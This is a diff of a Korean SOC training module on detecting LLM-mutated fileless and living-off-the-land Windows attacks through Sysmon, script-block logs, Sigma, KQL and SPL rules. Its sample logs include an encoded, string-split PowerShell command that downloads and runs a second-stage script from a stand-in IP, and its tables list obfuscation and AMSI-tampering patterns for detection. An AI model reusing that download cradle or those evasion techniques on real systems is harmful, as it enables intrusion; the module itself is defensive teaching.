@@ -95,24 +95,32 @@ AI는 새로운 취약점을 발명하기보다, **기존 회피 기법을 더 �
 | **변수·함수 이름** | `$msg` → `$xkqzpvra` | 해시 변경, 문자열 시그니처 무력화 |
 | **제어 흐름** | 같은 일을 하는 `if`/`switch`/반복문 순서 바꾸기, 쓸모없는 코드 끼워 넣기 | 구조 기반 시그니처 무력화 |
 | **문자열 쪼개기** | `"Invoke-"` + `"Expression"`처럼 나눠 붙이기 | 위험 단어 검색 우회 |
-| **인코딩 계층** | Base64, 문자 코드 배열, 압축을 여러 겹으로 | 명령줄만 봐서는 내용을 알 수 없음 |
+| **인코딩·암호화 계층** | Base64, XOR, AES, 문자 코드 배열, 압축을 여러 겹으로 씌우고 실행 직전에 메모리에서만 풀기 | 명령줄이나 파일만 봐서는 내용을 알 수 없음 |
 
 결과적으로 **샘플마다 해시와 정적 시그니처가 달라져**, 정적 탐지 룰의 수명이 매우 짧아집니다. 사람이 손으로 하던 이 작업을 LLM이 몇 초 만에 수백 가지로 해 주는 것이 달라진 점입니다.
+
+**왜 해시가 이렇게 쉽게 바뀌나: 눈사태 효과(Avalanche Effect).** SHA-256 같은 해시 함수는 입력이 단 1비트만 달라져도(공백 한 칸, 변수 이름 한 글자) 결과가 완전히 다른 값이 되도록 설계되어 있습니다. 원래는 위·변조를 잡아내기 위한 좋은 성질인데, 공격자 입장에서는 "아주 조금만 바꿔도 처음 보는 파일이 된다"는 뜻이 됩니다.
+
+![LLM 변형 엔진. 기능이 고정된 원본 스크립트가 LLM 변형 엔진을 거치면 실행이나 배포 때마다 다시 쓰여, 변수명 무작위화와 Base64 인코딩, XOR 암호화와 문자열 쪼개기, 가짜 주석과 제어 흐름 뒤섞기를 적용한 세 가지 변형이 나온다. 세 변형의 SHA-256 해시는 모두 달라 해시 차단 목록을 통과한다. 공백 한 칸만 바뀌어도 해시가 완전히 달라지는 눈사태 효과 때문이다.](figures/llm-mutation-engine.svg)
+
+!!! example "문자열을 쪼개 정적 룰을 피하는 예"
+    분석가가 자격증명 탈취 도구 이름인 `"Invoke-Mimikatz"`를 YARA 룰이나 문자열 시그니처로 등록하면, 변형 엔진은 `"Inv" + "oke-" + "Mimi" + "katz"`처럼 조각냈다가 실행할 때 이어 붙입니다. 파일 안에는 그 단어가 통째로 한 번도 나오지 않으니 정적 룰은 놓칩니다. 하지만 **실행 직전에 붙은 결과는 AMSI와 4104에 그대로 보입니다**(4.2절). 그래서 문자열 탐지는 파일이 아니라 **실행 시점의 로그**에 걸어야 오래 갑니다.
 
 ### 2.2. LotL: 정상 도구로 하는 공격 { #lotl }
 
 **LOLBin**은 "공격자가 가져온 도구"가 아니라 "원래 거기 있던 도구"라서, 실행 자체만으로는 이상하지 않습니다. 탐지 포인트는 **누가, 어떤 인자로, 어떤 부모 아래에서** 실행했느냐입니다.
 
-| 도구 | 정상 용도 | 공격자가 악용하는 방식 (개념) | ATT&CK |
-|---|---|---|---|
-| `powershell.exe` | 시스템 관리 자동화 | 인코딩된 명령 실행, 메모리에서 코드 실행 | T1059.001 |
-| `cmd.exe` | 명령 프롬프트 | 다른 도구를 연쇄 실행하는 발판 | T1059.003 |
-| `wmic.exe` / WMI | 원격 관리·정보 조회 | 원격 실행, 정보 수집 | T1047 |
-| `certutil.exe` | 인증서 관리 | 파일 다운로드, Base64 디코딩 | T1105, T1140 |
-| `mshta.exe` | HTML 애플리케이션 실행 | 원격 스크립트 실행 | T1218.005 |
-| `rundll32.exe` | DLL 함수 실행 | 악성 DLL 실행 | T1218.011 |
-| `regsvr32.exe` | DLL 등록 | 원격 스크립트·DLL 실행 | T1218.010 |
-| `bitsadmin.exe` | 백그라운드 파일 전송 | 파일 다운로드, 지속성 | T1197 |
+| 도구 | 정상 용도 | 공격자가 악용하는 방식 (개념) | 로그에서 찾을 흔적 | ATT&CK |
+|---|---|---|---|---|
+| `powershell.exe` / `pwsh.exe` | 시스템 관리 자동화 | 인코딩된 명령 실행, 원격 스크립트를 메모리로 받아 바로 실행 | `-enc`, `-w hidden`, `IEX`, `DownloadString`, 4104의 풀린 코드 | T1059.001 |
+| `cmd.exe` | 명령 프롬프트 | 다른 도구를 연쇄 실행하는 발판 | 문서·브라우저가 부모인 `cmd.exe` | T1059.003 |
+| `wscript.exe` / `cscript.exe` | VBScript·JScript 실행 | 메일 첨부 스크립트 실행 | 다운로드 폴더의 `.vbs`/`.js` 실행 | T1059.005, T1059.007 |
+| `wmic.exe` / WMI (`WmiPrvSE.exe`) | 원격 관리·정보 조회 | 원격 프로세스 생성, **파일 없이 남는 지속성(WMI 이벤트 구독)** | `WmiPrvSE.exe`가 부모인 스크립트, Sysmon 19~21 | T1047, T1546.003 |
+| `certutil.exe` | 인증서 관리 | 원래 용도와 무관한 파일 다운로드, Base64 디코딩 | `-urlcache`, `-split`, `-decode` 인자 | T1105, T1140 |
+| `mshta.exe` | HTML 애플리케이션(`.hta`) 실행 | 외부 URL의 HTA를 불러 안의 VBScript/JScript 실행 | 명령줄의 `http(s)://`, 외부 IP 연결(Sysmon 3) | T1218.005 |
+| `rundll32.exe` | DLL 함수 실행 | 악성 DLL이나 스크립트 실행 | 이상한 경로의 DLL, 외부 연결 | T1218.011 |
+| `regsvr32.exe` | DLL·COM 등록 | 원격 스크립트릿(`.sct`) 불러오기 | `/i:http…`, `scrobj.dll` 로드, 외부 연결 | T1218.010 |
+| `bitsadmin.exe` | 백그라운드 파일 전송 | 파일 다운로드, 지속성 | `/transfer`, `/addfile` 인자 | T1197 |
 
 !!! tip "LOLBAS 프로젝트"
     어떤 윈도우 도구가 어떻게 악용될 수 있는지는 [LOLBAS 프로젝트](https://lolbas-project.github.io/)에 정리되어 있습니다. ASD도 LotL 가이드에서 이 목록을 참고 자료로 소개합니다. 탐지 룰을 만들 때 "우리 회사에서 이 도구를 정상적으로 쓰는 사람이 누구인가"부터 확인하세요.
@@ -131,21 +139,29 @@ AI는 새로운 취약점을 발명하기보다, **기존 회피 기법을 더 �
 
 | 노리는 대상 | 무엇을 하려는가 | 방어자가 볼 수 있는 흔적 |
 |---|---|---|
-| **AMSI** | 스크립트 내용을 백신에 넘기는 과정을 방해 | 4104 로그에 AMSI 관련 문자열이 담긴 스크립트, EDR 변조 경보 |
-| **ETW** | 보안 도구로 가는 이벤트 흐름을 끊음 | 특정 이벤트가 갑자기 끊기는 **로그 공백** |
+| **AMSI** | 실행 중인 프로세스 메모리 안의 `amsi.dll` 검사 함수를 "이상 없음"만 돌려주도록 덮어씀 (**메모리 패치**) | 4104에 `AmsiUtils`, `amsiInitFailed`, `AmsiScanBuffer` 같은 문자열이 담긴 스크립트, EDR 변조 경보 |
+| **ETW** | `ntdll.dll`의 ETW 기록 함수를 메모리에서 무력화해 보안 도구로 가는 이벤트 흐름을 끊음 | 특정 프로세스의 이벤트가 갑자기 끊기는 **로그 공백**, EDR 센서 상태 경보 |
 | **이벤트 로그** | 로그 삭제·서비스 중지 | 보안 로그 삭제 1102, 시스템 로그 삭제 104, Sysmon 서비스 상태 변경 4, 설정 변경 16 |
 | **PowerShell 다운그레이드** | 로깅·AMSI가 없는 PowerShell 2.0으로 실행 | Windows PowerShell 로그 400의 `EngineVersion=2` |
+
+!!! info "주의: `amsi.dll` 로드 자체는 정상입니다"
+    PowerShell은 시작할 때마다 원래 `amsi.dll`을 불러옵니다. 그래서 "PowerShell이 `amsi.dll`을 로드했다(Sysmon 7)"는 탐지 조건으로 쓸 수 없습니다. 메모리 패치는 이미 불러온 DLL의 내용을 바꾸는 것이라 Sysmon 7에 새로 찍히지도 않습니다. 대신 **패치를 시도하는 코드가 4104에 남는 것**(AMSI가 꺼지기 전에 그 코드 자체가 기록됨)과 **EDR의 변조 탐지**에 기대야 합니다.
 
 !!! warning "'아무 일도 없음'도 신호다"
     평소 하루 수천 건씩 들어오던 PC의 Sysmon 로그가 갑자기 0건이 되었다면, 조용해진 것이 아니라 **센서가 꺼졌을 가능성**이 있습니다. 로그 수집량 자체를 모니터링하세요.
 
 ### 2.5. 전술·기술 매핑 { #attack-mapping }
 
-| 전술 (Tactic) | 이 모듈의 핵심 행위 | 대표 기술 |
-|---|---|---|
-| **Execution (실행)** | OS 내장 스크립트 인터프리터와 관리 도구를 엮은 비정상 실행 | T1059.001, T1059.003, T1047 |
-| **Defense Evasion (방어 회피)** | AI 코드 변형, 인코딩·난독화, 정상 바이너리 대리 실행, 파일리스, 로깅 방해 | T1027, T1140, T1218, T1620, T1562.001, T1562.002 |
-| **Discovery (탐색)** | 실행 직후 권한, 보안 제품 상태, 호스트 정보 수집 | T1033, T1518.001, T1082 |
+| 전술 (Tactic) | 기술 ID | 기술명 | 이 모듈에서의 행위 |
+|---|---|---|---|
+| **Execution** | `T1059.001` / `.005` | Command and Scripting Interpreter (PowerShell, Visual Basic) | PowerShell, VBScript, JScript를 이용한 파일리스 명령 실행 |
+| **Execution** | `T1047` | Windows Management Instrumentation | WMI를 이용한 은밀한 프로세스 생성과 원격 실행 |
+| **Defense Evasion** | `T1027.010` | Obfuscated Files or Information: Command Obfuscation | LLM 기반 다단계 인코딩, 문자열 쪼개기, 제어 흐름 난독화 |
+| **Defense Evasion** | `T1140` | Deobfuscate/Decode Files or Information | 실행 직전 메모리에서 Base64·XOR 풀기, `certutil -decode` |
+| **Defense Evasion** | `T1218.005` / `.010` / `.011` | System Binary Proxy Execution (Mshta, Regsvr32, Rundll32) | 서명된 정상 윈도우 도구를 대리 실행 수단으로 악용 |
+| **Defense Evasion** | `T1562.001` | Impair Defenses: Disable or Modify Tools | 프로세스 메모리의 AMSI·ETW 함수 패치 |
+| **Defense Evasion** | `T1055` / `T1620` | Process Injection / Reflective Code Loading | 정상 프로세스(`explorer.exe`, `svchost.exe`) 메모리에 코드 주입, 디스크 없이 코드 로드 |
+| **Discovery** | `T1033` / `T1518.001` / `T1082` | System Owner/User, Security Software, System Information Discovery | 실행 직후 권한·보안 제품 상태·호스트 정보 수집 |
 
 ---
 
@@ -158,10 +174,10 @@ AI는 새로운 취약점을 발명하기보다, **기존 회피 기법을 더 �
 | 통제 | 무엇을 하나 | ASD 기준과의 연결 |
 |---|---|---|
 | **애플리케이션 제어** (App Control for Business(구 WDAC), AppLocker) | 허용 목록(Allowlist)에 있는 프로그램·스크립트만 실행 | Essential Eight: 애플리케이션 통제 |
-| **PowerShell 제한 언어 모드 (CLM)** | 애플리케이션 제어가 켜지면 PowerShell이 위험한 기능(.NET·Win32 API 직접 호출 등)을 막는 모드로 실행됨 | 애플리케이션 통제와 함께 동작 |
+| **PowerShell 제한 언어 모드 (CLM)** | 애플리케이션 제어가 켜지면 PowerShell이 위험한 기능(.NET 리플렉션, P/Invoke로 Win32 API 직접 호출 등)을 막는 모드로 실행됨. AMSI 메모리 패치나 파일리스 주입 스크립트는 이런 기능이 필요하므로 **실행 단계에서 오류로 멈춤** | 애플리케이션 통제와 함께 동작 (환경 변수만으로 켜는 방식은 쉽게 우회되므로 애플리케이션 제어로 강제) |
 | **공격 표면 축소(ASR) 규칙** | 예: "Office 앱이 자식 프로세스를 만들지 못하게 차단", "난독화 가능성이 있는 스크립트 실행 차단", "Office 앱이 실행 파일 콘텐츠를 만들지 못하게 차단" | Essential Eight: 사용자 애플리케이션 강화, Office 매크로 설정 |
 | **PowerShell 2.0 제거** | 로깅·AMSI가 없는 옛 엔진으로의 다운그레이드 차단 | 사용자 애플리케이션 강화 |
-| **로컬 관리자 권한 제거** | 일반 사용자 계정이 보안 설정·로깅을 끄지 못하게 | Essential Eight: 관리자 권한 제한 |
+| **로컬 관리자 권한 제거** | 일반 사용자 계정이 보안 설정·로깅을 끄거나, 다른 프로세스 메모리에 접근하는 권한(`SeDebugPrivilege`)을 쓰지 못하게 | Essential Eight: 관리자 권한 제한 |
 
 !!! info "ASD Essential Eight → ASD Essentials"
     ASD는 2026년 10월 Essential Eight의 후속인 **ASD Essentials**를 발표했습니다. 전환 기간에는 기존 Essential Eight 의무도 유효하며, 위 통제들은 두 프레임워크 모두에서 핵심입니다. ([Module 1](module-1.md#essential-eight-patching) 참고)
@@ -182,15 +198,16 @@ Sysmon 설정은 처음부터 직접 쓰기보다 **SwiftOnSecurity** 또는 **O
 
 ---
 
-## 4. 행위 기반 탐지 3대 축 { #behaviour-detection }
+## 4. 행위 기반 탐지 4대 축 { #behaviour-detection }
 
-해시를 버리는 대신, 공격자가 코드를 아무리 바꿔도 **숨기기 어려운 세 가지 행위 영역**을 봅니다.
+해시를 버리는 대신, 공격자가 코드를 아무리 바꿔도 **숨기기 어려운 네 가지 행위 영역**을 봅니다.
 
 | 탐지 축 | 핵심 관점 | 왜 효과적인가 |
 |---|---|---|
 | **① 프로세스 계보** | 문서 편집기·브라우저·서비스 같은 비정상 부모에서 스크립트 도구가 연달아 실행되는 구조 | 코드 모양과 해시가 바뀌어도 부모-자식 사슬은 그대로 드러남 |
 | **② 스크립트 복호화 내용** | 다단계 난독화가 풀린 뒤 실행 직전에 기록되는 최종 스크립트 | 겉의 인코딩을 무력화하고 실제 의도를 봄 |
 | **③ 메모리·무결성·센서 상태** | 다른 프로세스 메모리 접근, 미서명 모듈 로드, 로깅 중단 | 파일리스 동작과 가시성 무력화 시도를 조기에 포착 |
+| **④ 스크립트 엔진·LOLBin의 외부 직접 통신** | `mshta.exe`, `certutil.exe`, `rundll32.exe`, `regsvr32.exe`, `powershell.exe`가 외부 공인 IP로 직접 연결 | 2단계 페이로드를 받아 오는 순간을 포착. 코드가 바뀌어도 "받아 와야 한다"는 사실은 바뀌지 않음 |
 
 ### 4.1. 축 ①: 프로세스 계보 분석 { #process-lineage }
 
@@ -216,9 +233,11 @@ Sysmon 설정은 처음부터 직접 쓰기보다 **SwiftOnSecurity** 또는 **O
 | 단서 | 예시 | 의미 |
 |---|---|---|
 | 인코딩 실행 옵션 | `-EncodedCommand`, `-enc`, `-e` 뒤에 긴 Base64 | 내용을 숨기려는 시도 (관리 도구도 쓰므로 단독 판단 금지) |
+| 은폐 실행 옵션 조합 | `-NoProfile`(`-nop`) + `-NonInteractive`(`-noni`) + `-WindowStyle Hidden`(`-w hidden`) + `-ExecutionPolicy Bypass`(`-ep bypass`) + `-enc` | 하나하나는 관리 스크립트에도 쓰이지만, **여러 개가 함께** 붙으면 전형적인 은폐 실행 패턴 |
+| 원격 코드 받아 실행 | `Net.WebClient`, `DownloadString`, `Invoke-WebRequest` + `IEX` | 파일을 남기지 않고 인터넷에서 받은 코드를 바로 실행 |
 | 디코딩 함수 | `FromBase64String`, `[Convert]::` | 스크립트 안에서 또 한 번 풀기 |
 | 문자열로 만든 코드 실행 | `Invoke-Expression`, `IEX`, `iex` | 문자열을 코드로 실행 (난독화의 마지막 단계에 흔함) |
-| 비정상 문자 비율 | 백틱(`` ` ``), `+`, `[char]` 반복, 대소문자 뒤섞기 | 단어 검색을 피하려는 쪼개기 |
+| 비정상 문자 비율 | 백틱(`` ` ``), `^`, `+`, `$`, `%`, 괄호, `[char]` 반복, 대소문자 뒤섞기 | 단어 검색을 피하려는 쪼개기. 사람이 쓴 관리 스크립트는 영어 단어와 공백이 대부분이라 **특수문자 비율**이 엔트로피보다 더 잘 구분되는 경우가 많음 |
 | 보안 제품 조회 | `Get-MpComputerStatus`, `Get-MpPreference` | 백신 상태 확인 (탐색) |
 
 !!! warning "엔트로피만 믿으면 안 되는 이유 (실습에서 확인한 것)"
@@ -234,7 +253,20 @@ Sysmon 설정은 처음부터 직접 쓰기보다 **SwiftOnSecurity** 또는 **O
 | Sysmon **25** (ProcessTampering) | 실행 중인 프로세스 이미지가 바뀜 | 프로세스 할로잉 등 |
 | Sysmon **4**, **16** / 보안 **1102** | 센서 상태·설정 변경 / 로그 삭제 | 센서 무력화·흔적 지우기 |
 
-### 4.4. 오탐(False Positive) 튜닝 원칙 { #fp-principles }
+### 4.4. 축 ④: 스크립트 엔진·LOLBin의 외부 직접 통신 { #lolbin-network }
+
+평소 인터넷과 통신하는 것은 대부분 브라우저(`chrome.exe`, `msedge.exe`)나 업데이트 서비스입니다. 반면 `mshta.exe`, `certutil.exe`, `rundll32.exe`, `regsvr32.exe`가 **사내 업데이트 서버가 아닌 외부 공인 IP로 직접 연결**(Sysmon Event ID 3)하는 것은 2단계 페이로드를 받아 오는(Stage 2 fetch) 전형적인 징후입니다.
+
+| 프로세스 | 외부 직접 연결이 의심스러운 정도 | 메모 |
+|---|---|---|
+| `mshta.exe`, `regsvr32.exe` | 매우 높음 | 정상 업무에서 인터넷에 직접 나갈 일이 거의 없음 |
+| `certutil.exe` | 높음 | 인증서 폐기 목록(CRL) 확인 같은 정상 통신이 있으므로 대상 도메인 확인 |
+| `rundll32.exe` | 중간 | 일부 정상 구성요소가 통신하므로 기준선 필요 |
+| `powershell.exe` | 중간 | 관리 스크립트도 인터넷을 쓰므로 **부모 프로세스·명령줄과 함께** 판단 |
+
+이 축은 축 ①·②와 묶을 때 강해집니다. 예를 들어 "`WINWORD.EXE`가 띄운 `powershell.exe`가 몇 초 안에 외부 IP로 연결"은 세 신호가 한 사슬로 이어진 것입니다(5.1절 예시 ②).
+
+### 4.5. 오탐(False Positive) 튜닝 원칙 { #fp-principles }
 
 사내 IT 운영팀의 배포 도구나 관리 스크립트도 같은 도구를 씁니다. 모든 실행을 경보로 올리면 SOC가 금방 지칩니다.
 
@@ -243,7 +275,7 @@ Sysmon 설정은 처음부터 직접 쓰기보다 **SwiftOnSecurity** 또는 **O
 3. **관리 작업은 서명된 파이프라인으로:** 관리 스크립트에 코드 서명을 하면, "서명 없는 스크립트"라는 강한 탐지 조건을 쓸 수 있습니다.
 
 !!! abstract "1~4장 한 줄 정리"
-    해시와 겉모습은 AI가 쉽게 바꾼다. 그래서 **실행을 좁히고(애플리케이션 제어·ASR), 보이게 하고(Sysmon·4104), 계보·풀린 코드·메모리 접근이라는 바뀌지 않는 행위**를 본다.
+    해시와 겉모습은 AI가 쉽게 바꾼다. 그래서 **실행을 좁히고(애플리케이션 제어·ASR), 보이게 하고(Sysmon·4104), 계보·풀린 코드·메모리 접근·외부 통신이라는 바뀌지 않는 행위**를 본다.
 
 ---
 
@@ -295,6 +327,58 @@ Sysmon 설정은 처음부터 직접 쓰기보다 **SwiftOnSecurity** 또는 **O
 
 인코딩된 명령을 직접 풀어 보면 4104의 내용과 정확히 같습니다(Lab 3-A의 방법으로 확인할 수 있습니다). 두 로그를 **같은 PC + 같은 시각 + 프로세스 ID**로 묶어 보는 것이 분석의 기본입니다.
 
+#### 예시 ②: 이중 난독화 + 2단계 페이로드 다운로드 { #log-sample-stage2 }
+
+이번에는 공격자가 **문자열 쪼개기와 Base64 인코딩을 겹쳐** 걸고, 외부에서 추가 스크립트(2단계 페이로드)를 메모리로 받아 실행하려 한 경우입니다.
+
+```json
+[
+  {
+    "EventID": 1,
+    "UtcTime": "2026-12-11 03:45:12.401",
+    "Computer": "FIN-WS-042.corp.local",
+    "User": "CORP\\sarah.lee",
+    "ProcessId": 7720,
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "ParentCommandLine": "\"WINWORD.EXE\" /n \"C:\\Users\\sarah.lee\\Downloads\\Invoice_2026.docm\"",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoP -NonI -W Hidden -Ep Bypass -Enc JABhAD0AJwBJAG4AdgAnADsAIAAkAGIAPQAnAG8AawBlAC0ARQB4AHAAJwA7ACAAJABjAD0AJwByAGUAcwBzAGkAbwBuACcAOwAgACYAKAAkAGEAKwAkAGIAKwAkAGMAKQAgACgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAFMAdAByAGkAbgBnACgAJwBoAHQAdABwADoALwAvADEAOQA4AC4ANQAxAC4AMQAwADAALgA3ADcALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQApAA=="
+  },
+  {
+    "EventID": 4104,
+    "TimeCreated": "2026-12-11T03:45:12.890Z",
+    "Computer": "FIN-WS-042.corp.local",
+    "ProcessId": 7720,
+    "ScriptBlockText": "$a='Inv'; $b='oke-Exp'; $c='ression'; &($a+$b+$c) ((New-Object Net.WebClient).DownloadString('http://198.51.100.77/stage2.ps1'))"
+  },
+  {
+    "EventID": 3,
+    "UtcTime": "2026-12-11 03:45:13.120",
+    "Computer": "FIN-WS-042.corp.local",
+    "ProcessId": 7720,
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "Initiated": "true",
+    "DestinationIp": "198.51.100.77",
+    "DestinationPort": 80
+  }
+]
+```
+
+| 단서 | 어디서 | 의미 |
+|---|---|---|
+| `-NoP -NonI -W Hidden -Ep Bypass -Enc` | Sysmon 1 | 은폐 실행 옵션 다섯 개가 한꺼번에 (4.2절) |
+| `$a='Inv'; $b='oke-Exp'; …` | 4104 | Base64를 풀어도 또 한 겹: `Invoke-Expression`을 쪼개서 숨김. 그래도 4104에는 **조각과 조합 방법이 그대로** 보임 |
+| `DownloadString('http://198.51.100.77/…')` | 4104 | 인터넷에서 스크립트를 받아 파일 없이 바로 실행 |
+| `DestinationIp 198.51.100.77:80` | Sysmon 3 | 실제로 외부에 연결함 → **축 ④** |
+| `ProcessId 7720` | 세 로그 모두 | 같은 프로세스 → 하나의 사건으로 묶음 |
+
+`&($a+$b+$c)`로 `Invoke-Expression`이 실행되면, 받아 온 `stage2.ps1`의 내용도 **별도의 4104 블록으로 다시 기록**됩니다. 그 블록을 찾으면 2단계 페이로드가 무엇을 했는지까지 볼 수 있습니다.
+
+!!! info "원문 로그 샘플에서 고친 점"
+    - 원문은 Sysmon 1의 `Hashes`를 "공격자가 매번 바꾸는 값"으로 설명했지만, 이 필드는 **실행된 프로그램 파일(`powershell.exe`)의 해시**입니다. LotL에서는 정상 윈도우 파일이라 매번 **같은 값**이 나오고, 바뀌는 것은 명령줄과 스크립트 내용입니다. (원문의 해시 값은 `test`라는 단어의 SHA-256이기도 했습니다.)
+    - 원문의 Base64를 풀면 `IEX (…).DownloadString(…)`이 나와, 함께 적힌 4104의 쪼갠 문자열과 맞지 않았습니다. 위 예시는 4104 내용을 실제로 인코딩한 값으로 맞췄습니다.
+    - 매크로는 `.docx`에 담을 수 없어 `.docm`으로 고쳤습니다.
+
 ### 5.2. Sigma 룰 ① — Office 앱이 스크립트 엔진·LOLBin을 실행 { #sigma-office-child }
 
 ```yaml
@@ -326,6 +410,8 @@ detection:
             - '\POWERPNT.EXE'
             - '\OUTLOOK.EXE'
             - '\MSACCESS.EXE'
+            - '\AcroRd32.exe'
+            - '\Acrobat.exe'
     selection_child:
         Image|endswith:
             - '\powershell.exe'
@@ -343,7 +429,22 @@ falsepositives:
 level: high
 ```
 
-`process_creation` 분류는 Sysmon 1과 보안 4688 양쪽에 적용됩니다. 룰 안에 **스크립트 내용이나 해시가 전혀 없다**는 점에 주목하세요. 그래서 코드가 몇 번을 바뀌어도 계속 탐지됩니다.
+`process_creation` 분류는 Sysmon 1과 보안 4688 양쪽에 적용됩니다. 룰 안에 **스크립트 내용이나 해시가 전혀 없다**는 점에 주목하세요. 그래서 코드가 몇 번을 바뀌어도 계속 탐지됩니다. PDF 뷰어(`AcroRd32.exe`, `Acrobat.exe`)도 문서 프로그램이라 부모 목록에 넣었습니다.
+
+!!! tip "정상 업무 예외는 `filter`로 좁게"
+    재무팀의 오래된 엑셀 매크로가 사내 배치 파일을 `cmd.exe`로 실행하는 경우처럼, 확인된 정상 업무가 있다면 부모·자식 조건은 그대로 두고 **정확한 명령줄만** 예외로 뺍니다. 그 외 인자(`-enc`, 외부 URL 등)가 붙으면 계속 경보가 울립니다.
+
+    ```yaml
+    detection:
+        # selection_parent / selection_child: same as above
+        filter_erp_sync:
+            ParentImage|endswith: '\EXCEL.EXE'
+            Image|endswith: '\cmd.exe'
+            CommandLine|contains: 'netlogon\erp_sync.bat'
+        condition: all of selection_* and not filter_erp_sync
+    ```
+
+브라우저(`chrome.exe`, `msedge.exe`)가 부모인 경우도 의심스럽지만 정상 확장 프로그램·다운로드 실행 때문에 오탐이 많으므로, 같은 룰에 넣기보다 **별도 룰(심각도 medium)**로 운영하는 것을 권합니다.
 
 ### 5.3. Sigma 룰 ② — 스크립트에서 보안 제품 상태 조회 (4104) { #sigma-4104 }
 
@@ -380,7 +481,63 @@ level: medium
 
 이 룰은 단독으로는 관리 스크립트도 잡기 때문에 `medium`입니다. **룰 ①이 같은 PC에서 몇 분 안에 함께 울리면** 심각도를 올리는 식으로 상관분석하세요.
 
-### 5.4. KQL (Microsoft Defender for Endpoint 고급 헌팅) { #kql }
+### 5.4. Sigma 룰 ③ — LOLBin이 외부 공인 IP로 직접 연결 (Sysmon 3) { #sigma-lolbin-network }
+
+```yaml
+title: Commonly Abused Windows Binary Connecting Directly to a Public IP
+id: 4e6a1c8d-3b2f-4d7e-8a9c-1f0b2e3d4c5a
+status: experimental
+description: |
+    Detects mshta, regsvr32, rundll32 or certutil initiating outbound network
+    connections to non-private addresses, a common sign of fetching a second-stage
+    payload through a trusted Windows binary.
+references:
+    - https://attack.mitre.org/techniques/T1218/
+author: BlueTeam SOC Course
+date: 2026-12-11
+tags:
+    - attack.defense-evasion
+    - attack.t1218.005
+    - attack.t1218.010
+    - attack.t1218.011
+    - attack.command-and-control
+    - attack.t1105
+logsource:
+    category: network_connection
+    product: windows
+detection:
+    selection:
+        Initiated: 'true'
+        Image|endswith:
+            - '\mshta.exe'
+            - '\regsvr32.exe'
+            - '\rundll32.exe'
+            - '\certutil.exe'
+    filter_private:
+        DestinationIp|cidr:
+            - '10.0.0.0/8'
+            - '172.16.0.0/12'
+            - '192.168.0.0/16'
+            - '127.0.0.0/8'
+    condition: selection and not filter_private
+falsepositives:
+    - certutil checking certificate revocation lists (CRL) on public CAs
+    - Legitimate components using rundll32 to reach vendor update services
+level: medium
+```
+
+Defender for Endpoint를 쓴다면 같은 조건을 KQL로 이렇게 찾습니다.
+
+```kql
+DeviceNetworkEvents
+| where Timestamp > ago(1d)
+| where InitiatingProcessFileName in~ ("mshta.exe", "regsvr32.exe", "rundll32.exe", "certutil.exe")
+| where RemoteIPType == "Public"
+| project Timestamp, DeviceName, InitiatingProcessFileName, InitiatingProcessCommandLine,
+          InitiatingProcessParentFileName, RemoteIP, RemotePort, RemoteUrl
+```
+
+### 5.5. KQL (Microsoft Defender for Endpoint 고급 헌팅) { #kql }
 
 **① Office → 스크립트 엔진 계보: 명령줄이 몇 가지로 바뀌었나**
 
@@ -413,27 +570,38 @@ DeviceProcessEvents
 
 정규식은 `-e`, `-enc`, `-EncodedCommand`처럼 **줄여 쓴 형태**까지 잡고, 그 뒤에 40자 이상의 Base64가 오는 경우만 봅니다. PowerShell은 옵션 이름을 줄여 써도 알아듣기 때문에, `-EncodedCommand`라는 단어 하나만 찾는 룰은 쉽게 우회됩니다.
 
-### 5.5. Splunk SPL (Sysmon) { #spl }
+### 5.6. Splunk SPL (Sysmon) { #spl }
 
 ```spl
 index=windows source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1
 | eval parent=lower(mvindex(split(ParentImage, "\\"), -1)),
        child=lower(mvindex(split(Image, "\\"), -1))
-| search parent IN ("winword.exe","excel.exe","powerpnt.exe","outlook.exe")
-         child IN ("powershell.exe","pwsh.exe","cmd.exe","wscript.exe","cscript.exe","mshta.exe","rundll32.exe","regsvr32.exe","certutil.exe")
-| stats count, dc(CommandLine) as distinct_cmdlines, values(host) as hosts, values(User) as users by parent, child
+| where match(parent, "^(winword|excel|powerpnt|outlook|msaccess|acrord32|acrobat)\.exe$")
+    AND match(child, "^(powershell|pwsh|cmd|wscript|cscript|mshta|rundll32|regsvr32|certutil)\.exe$")
+| eval cmd=lower(CommandLine)
+| eval obfuscation_hint=case(
+        match(cmd, "\s-e[a-z]*\s+[a-z0-9+/=]{40,}"), "encoded",
+        match(cmd, "frombase64string|invoke-expression|\biex\b|downloadstring|net\.webclient"), "decode_or_download",
+        match(cmd, "-w(indowstyle)?\s+hidden"), "hidden_window",
+        true(), "none")
+| stats count, dc(CommandLine) as distinct_cmdlines, values(obfuscation_hint) as hints,
+        values(host) as hosts, values(User) as users, latest(CommandLine) as last_cmd
+        by parent, child
 | sort - count
 ```
 
-!!! warning "필드·소스 이름은 환경마다 다릅니다"
-    Sysmon을 어떤 애드온·방식으로 수집하느냐에 따라 인덱스·소스·필드 이름이 다릅니다. 먼저 `| head 5`로 실제 이름을 확인한 뒤 맞춰 쓰세요.
+`obfuscation_hint`는 경보 여부가 아니라 **분석 우선순위**를 정하는 꼬리표입니다. 부모-자식 계보에 걸린 것 중 `encoded`나 `decode_or_download`가 붙은 묶음부터 보세요.
 
-### 5.6. 오탐 튜닝 팁 { #fp-tuning }
+!!! warning "필드·소스 이름은 환경마다 다릅니다"
+    Sysmon을 어떤 애드온·방식으로 수집하느냐에 따라 인덱스·소스(`XmlWinEventLog:…` 또는 `WinEventLog:…`)·필드 이름이 다릅니다. 먼저 `| head 5`로 실제 이름을 확인한 뒤 맞춰 쓰세요.
+
+### 5.7. 오탐 튜닝 팁 { #fp-tuning }
 
 | 오탐 원인 | 왜 걸리나 | 튜닝 방법 |
 |---|---|---|
-| **승인된 Office 추가 기능·매크로** | 업무용 매크로가 정상적으로 스크립트 실행 | 해당 문서·추가 기능의 경로와 **서명**을 함께 조건으로 예외. 매크로는 서명된 것만 허용하는 정책과 함께 운영 |
